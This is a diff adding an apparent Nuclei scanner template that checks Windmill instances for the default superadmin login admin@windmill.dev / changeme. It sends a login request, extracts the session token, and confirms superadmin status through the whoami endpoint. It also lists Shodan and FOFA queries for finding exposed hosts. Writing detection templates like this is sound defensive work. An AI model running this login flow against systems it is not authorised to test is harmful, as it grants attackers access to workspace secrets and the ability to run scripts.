@@ -1,0 +1,76 @@
+id: windmill-default-login
+
+info:
+  name: Windmill - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Windmill contains a default login caused by every self-hosted instance seeding the superadmin admin@windmill.dev with the password changeme, which stays active when the first-login setup is skipped, letting remote attackers sign in as superadmin, read workspace secrets and run arbitrary scripts on the workers.
+  reference:
+    - https://www.windmill.dev/docs/advanced/self_host
+    - https://github.com/windmill-labs/windmill/blob/v1.880.0/backend/migrations/20220123221903_first.up.sql
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: windmill
+    product: windmill
+    shodan-query: http.html:"Windmill" http.html:"svelte-global-loader"
+    fofa-query: title="Windmill" || app="Windmill"
+  tags: windmill,default-login
+
+variables:
+  username: "admin@windmill.dev"
+  password: "changeme"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /api/auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"email":"{{username}}","password":"{{password}}"}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        internal: true
+        dsl:
+          - 'regex("[A-Za-z0-9]{32}", body)'
+          - 'len(body) == 32'
+          - 'status_code == 200'
+        condition: and
+
+    extractors:
+      - type: regex
+        name: token
+        part: body
+        internal: true
+        regex:
+          - '[A-Za-z0-9]{32}'
+
+  - raw:
+      - |
+        GET /api/users/whoami HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer {{token}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"email\"\\s*:\\s*\"admin@windmill\\.dev\"", body)'
+          - 'regex("\"super_admin\"\\s*:\\s*true", body)'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
